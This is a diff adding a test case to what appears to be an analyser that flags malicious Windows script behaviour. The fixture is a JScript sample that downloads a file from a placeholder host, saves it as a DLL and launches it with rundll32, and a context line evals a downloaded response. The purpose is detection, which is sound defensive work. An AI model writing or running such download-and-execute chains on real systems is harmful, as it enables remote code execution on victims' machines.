@@ -573,3 +573,12 @@ test('names: a versioned ProgID, eval as a value (`(0, eval)`, `this["eval"]`)',
   assert.equal(run(XHR + 'this["eval"](x.responseText);').said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
   assert.deepEqual(run('var r = (0, eval)("1 + 1"); var t = typeof eval;').r.layers.map(l => l.text || l.code), ['1 + 1']);
 });
+
+test('launch: a program that is one of a few paths, each naming the same program, is that program', () => {
+  const src = XHR + SAVE('C:\\\\t\\\\a.dll') + SH
+    + "var f = new ActiveXObject('Scripting.FileSystemObject'); var p = WScript.Arguments.length ? sh.ExpandEnvironmentStrings('%SystemRoot%\\\\SysWOW64\\\\rundll32.exe') : sh.ExpandEnvironmentStrings('%SystemRoot%\\\\system32\\\\rundll32.exe');\n"
+    + "sh.Run(p + ' ' + f.GetFile('C:\\\\t\\\\a.dll').ShortPath + ',Start');";
+  assert.deepEqual(run(src).said, ['the answer to GET http://dl.example.invalid/next is saved to C:\\t\\a.dll and run (WScript.Shell.Run: rundll32)']);
+  // Two programs: which one is not known, nor whether it runs the file.
+  assert.deepEqual(run(src.replace('SysWOW64\\\\\\\\rundll32', 'SysWOW64\\\\\\\\notepad')).said, []);
+});
